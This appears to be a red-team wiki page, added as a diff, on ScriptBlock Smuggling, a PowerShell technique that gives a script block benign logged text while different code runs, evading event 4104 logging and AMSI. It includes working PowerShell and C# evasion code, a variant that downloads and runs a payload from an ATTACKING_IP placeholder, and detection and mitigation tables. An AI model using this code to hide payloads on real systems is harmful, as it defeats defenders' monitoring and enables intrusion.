@@ -1,0 +1,221 @@
+---
+title: "ScriptBlock Smuggling"
+description: "Spoofing PowerShell Script Block logs and bypassing AMSI with mismatched AST nodes"
+---
+
+## Theory
+
+PowerShell parses every command and script into an abstract syntax tree (AST). The root node is a `ScriptBlockAst`, and two of its parts decide what happens:
+
+* **Extent**: the source text of the block. Script Block Logging records that text in event **4104**, and AMSI scans it before compilation.
+* **EndBlock** (with the BeginBlock and ProcessBlock): the statements handed to the compiler and executed.
+
+Nothing in PowerShell checks that the Extent matches the executable blocks. We can build a `ScriptBlockAst` by hand, give it the Extent of a benign block and the `EndBlock` of another one, call `GetScriptBlock()`, then invoke the result. Script Block Logging and AMSI only ever receive the Extent text, so they see the benign command while the compiler runs the other code.
+
+| Part of the ScriptBlockAst | Role | Seen by |
+| :--- | :--- | :--- |
+| `Extent` | source text of the block | Script Block Logging (**4104**), AMSI scan |
+| `EndBlock` | statements to execute | compiler / CLR |
+| `BeginBlock`, `ProcessBlock`, `DynamicParamBlock` | other executable blocks | compiler / CLR |
+
+There is no reflection and no `amsi.dll` patch: the technique misleads the two consumers of the Extent instead of disabling them. The name follows the HTTP request smuggling parallel, code is sneaked through to compilation while the monitoring side sees something else.
+
+BC Security (Jacob Krasnov and Anthony Rose) published the technique in June 2024; Rose et al. cover the same AST mismatch in a 2024 paper, and Microsoft closed the report with no action.
+
+### Requirements
+
+* **Windows PowerShell 5.1 or PowerShell 7**: Script Block Logging behaves the same in both.
+* **The block has to be invoked**: a script block is only logged and scanned when it runs (`& $Sb` or `$Sb.Invoke()`).
+* **The wrapper is exposed**: the script that builds the AST is itself an ordinary script block and lands in event 4104 when it runs, in full. Only the smuggled EndBlock is hidden.
+* **The mismatch covers one script block**: other script blocks in the same process are logged and scanned as usual.
+
+### Related techniques
+
+| | ScriptBlock Smuggling | AMSI bypass | PowerShell logging tamper |
+| :--- | :--- | :--- | :--- |
+| What it changes | the AST of one script block | AMSI in the process (flag or `amsi.dll` bytes) | logging configuration or the ETW provider |
+| Reflection or memory patching | none | yes | yes |
+| Script Block Logging (**4104**) | records the spoofed Extent | records the executed code | stops recording |
+| AMSI | scans the spoofed Extent | disabled | still scans |
+| Scope | the crafted block | the process | the session or process |
+
+Reflection flags and `amsi.dll` patches are covered in [AMSI Bypass](/redteam/evasion/amsi), switching Script Block Logging off from the cached Group Policy settings in [ETW evasion](/redteam/evasion/etw-evasion), and reading event 4104 as an attacker in [PowerShell logging](/redteam/credentials/unsecured-credentials/powershell-logging).
+
+<Card href="/redteam/evasion/amsi" title="AMSI Bypass" />
+<Card href="/redteam/evasion/etw-evasion" title="ETW evasion" />
+
+## Practice
+
+### Build the spoofed script block
+
+The overload used here is `ScriptBlockAst(IScriptExtent, ParamBlockAst, NamedBlockAst, NamedBlockAst, NamedBlockAst, NamedBlockAst)`: extent, param block, begin block, process block, end block, dynamic param block. The extent and the end block come from two different `ScriptBlock` objects.
+
+<Tabs items={['PowerShell', 'C#']}>
+<Tab value="PowerShell">
+
+The minimal form is the one in the Atomic Red Team test: the log says `Hello`, `World` is executed.
+
+```powershell
+# Logged and scanned: the spoofed Extent
+$SpoofedAst = [ScriptBlock]::Create("Write-Output 'Hello'").Ast
+
+# Executed: only the EndBlock of this block is kept
+$ExecutedAst = [ScriptBlock]::Create("Write-Output 'World'").Ast
+
+$Ast = [System.Management.Automation.Language.ScriptBlockAst]::new(
+    $SpoofedAst.Extent,             # IScriptExtent, what 4104 and AMSI receive
+    $null,                          # ParamBlockAst
+    $null,                          # BeginBlock
+    $null,                          # ProcessBlock
+    $ExecutedAst.EndBlock.Copy(),   # the statements that actually run
+    $null                           # DynamicParamBlock
+)
+
+$Sb = $Ast.GetScriptBlock()
+
+# The block is only logged and scanned once invoked
+& $Sb
+```
+
+In an engagement the payload should not sit in the wrapper's text: fetch it at run time and keep only the benign command in the Extent.
+
+```powershell
+# The wrapper holds no payload, only the benign cover text
+$payload = (New-Object System.Net.WebClient).DownloadString('http://<ATTACKING_IP>/task.ps1')
+
+$SpoofedAst  = [ScriptBlock]::Create("Write-Output 'Hello'").Ast
+$ExecutedAst = [ScriptBlock]::Create($payload).Ast
+
+$Ast = [System.Management.Automation.Language.ScriptBlockAst]::new(
+    $SpoofedAst.Extent, $null, $null, $null, $ExecutedAst.EndBlock.Copy(), $null)
+
+$Sb = $Ast.GetScriptBlock()
+& $Sb
+```
+
+</Tab>
+
+<Tab value="C#">
+
+[BC-SECURITY/ScriptBlock-Smuggling](https://github.com/BC-SECURITY/ScriptBlock-Smuggling) (C# and PowerShell) holds the reference implementation. A .NET host builds the same AST with `System.Management.Automation.Language.ScriptBlockAst` and runs it in an in-process runspace, so no `powershell.exe` process is created.
+
+```csharp
+using System;
+using System.Collections.ObjectModel;
+using System.Management.Automation;
+using System.Management.Automation.Language;
+using System.Management.Automation.Runspaces;
+
+public class Program
+{
+    public static void Main()
+    {
+        ScriptBlock sb = BuildSpoofedBlock(@"Write-Output 'amsicontext'");
+
+        using (Runspace runSpace = RunspaceFactory.CreateRunspace())
+        {
+            runSpace.Open();
+            using (PowerShell ps = PowerShell.Create())
+            {
+                ps.Runspace = runSpace;
+                ps.AddCommand("Invoke-Command")
+                  .AddParameter("ScriptBlock", sb);
+                Collection<PSObject> results = ps.Invoke();
+                foreach (PSObject result in results) Console.WriteLine(result);
+            }
+        }
+    }
+
+    public static ScriptBlock BuildSpoofedBlock(string content)
+    {
+        // Benign extent, other end block
+        ScriptBlockAst spoofExtentAst = (ScriptBlockAst)ScriptBlock.Create("Write-Host 'Hello'").Ast;
+        ScriptBlockAst executableAst  = (ScriptBlockAst)ScriptBlock.Create(content).Ast;
+
+        ScriptBlockAst newAst = new ScriptBlockAst(
+            spoofExtentAst.Extent,
+            null,
+            null,
+            null,
+            (NamedBlockAst)executableAst.EndBlock.Copy(),
+            null
+        );
+
+        return newAst.GetScriptBlock();
+    }
+}
+```
+
+</Tab>
+</Tabs>
+
+<Callout type="info">
+
+The published PowerShell sample in the BC Security repository ends at `$Sb = $Ast.GetScriptBlock()`: nothing runs until the block is invoked. The C# sample does invoke it, through the `ScriptBlock` parameter of `Invoke-Command`.
+
+</Callout>
+
+### Spoofing through a cmdlet
+
+The `SmugglingCmdlet` project in the same repository declares a cmdlet with `[Cmdlet(VerbsLifecycle.Invoke, "Expression")]`. It takes the caller's string as the spoofed Extent and appends `Write-Output 'Your code was modified!'` to the block that runs, so event 4104 records the text the caller passed. The sample imports its DLL explicitly and calls the module-qualified name.
+
+```powershell
+# Load the DLL, then check what Invoke-Expression resolves to
+Import-Module 'C:\Temp\SmugglingCmdlet.dll' -ErrorAction Stop
+Get-Command Invoke-Expression -All | Select-Object Name, CommandType, ModuleName
+
+# The module-qualified call selects the DLL's cmdlet
+SmugglingCmdlet\Invoke-Expression 'Write-Output "Hello, World!"'
+```
+
+<Callout type="warn">
+
+Dropping a DLL named after the cmdlet into a `PSModulePath` folder does not by itself take over a bare `Invoke-Expression` call. Aliases and functions take precedence over cmdlets, and when two loaded modules export a cmdlet with the same name PowerShell selects the first module alphabetically. Confirm the resolution with `Get-Command Invoke-Expression -All` before relying on it.
+
+</Callout>
+
+### What ends up in the logs
+
+* **Event 4104** records the spoofed Extent, for example `Write-Output 'Nothing to see here :)'`, and no separate 4104 entry for the executed EndBlock.
+* **The wrapper script is recorded in 4104 too**, with its `ScriptBlockAst` construction and the copied EndBlock: the payload is hidden, not the fact that the block was spliced.
+* **Event 4103 (Module Logging)** still records the cmdlets the smuggled code invokes, parameters included: a test download showed `CommandInvocation(Invoke-WebRequest)` with its `Uri` and `OutFile` in 4103 while 4104 held the cover text.
+* **AMSI and Defender still scan the wrapper**: the out-of-the-box sample was blocked with `ScriptContainedMaliciousContent` and detected as `Trojan:PowerShell/ScriptSmug.A` (August 2024).
+* **The executed code itself** does not appear in 4104 and is not scanned, which is the point of the technique.
+
+## Detection
+
+| Indicator | Source |
+| :--- | :--- |
+| `ScriptBlockText` containing `ScriptBlockAst`, `.EndBlock.Copy()` or `GetScriptBlock` | **4104**, `Microsoft-Windows-PowerShell/Operational` (Windows PowerShell 5.1) or `PowerShellCore/Operational` (PowerShell 7) |
+| Wrapper script that fetches or decodes content and then builds a `ScriptBlockAst` | 4104, AMSI |
+| 4104 showing a benign command while the same run executed other cmdlets | Correlate **4104** with **4103** |
+| `CommandInvocation` entries for cmdlets that never appear in a 4104 entry | **4103** Module Logging |
+| AMSI alert naming the wrapper | AMSI provider; `Trojan:PowerShell/ScriptSmug.A` for the public sample (August 2024) |
+
+<Callout type="warn">
+
+Both event IDs depend on their logging option: Script Block Logging for 4104, Module Logging with the module list set to `*` for 4103. A host without 4104 has nothing to spoof, and a host with 4104 only loses sight of the executed cmdlets.
+
+</Callout>
+
+## Mitigation
+
+| Control | Where |
+| :--- | :--- |
+| Enable Module Logging (`*`) alongside Script Block Logging and forward both sources | Group Policy, `EnableScriptBlockLogging`, module list |
+| Alert on 4104 text that builds a `ScriptBlockAst` or copies an `EndBlock` | SIEM rule on 4104 |
+| Alert on cmdlets seen in 4103 that never appear in a 4104 entry | SIEM correlation |
+| Keep AMSI enabled and alert on its blocks of the wrapper | AMSI provider |
+| Synchronise the AST used for scanning and logging with the compiled blocks | PowerShell engine (fix proposed in the 2024 paper) |
+
+## Resources
+
+<ResourceCard href="https://bcsecurity.io/blog/scriptblock_smuggling/" title="bcsecurity.io" description="bcsecurity.io" />
+<ResourceCard href="https://github.com/BC-SECURITY/ScriptBlock-Smuggling" title="github.com" description="github.com" />
+<ResourceCard href="https://www.mdpi.com/2624-800X/4/2/8" title="www.mdpi.com" description="www.mdpi.com" />
+<ResourceCard href="https://dfir.ch/posts/scriptblock_smuggling/" title="dfir.ch" description="dfir.ch" />
+<ResourceCard href="https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.language.scriptblockast.-ctor?view=powershellsdk-7.4.0" title="learn.microsoft.com" description="learn.microsoft.com" />
+<ResourceCard href="https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_logging_windows" title="learn.microsoft.com" description="learn.microsoft.com" />
+<ResourceCard href="https://learn.microsoft.com/en-us/windows/win32/amsi/antimalware-scan-interface-portal" title="learn.microsoft.com" description="learn.microsoft.com" />
+<ResourceCard href="https://hacktricks.wiki/en/windows-hardening/av-bypass.html" title="hacktricks.wiki" description="hacktricks.wiki" />
+<ResourceCard href="https://hacktricks.wiki/en/windows-hardening/basic-powershell-for-pentesters/index.html" title="hacktricks.wiki" description="hacktricks.wiki" />
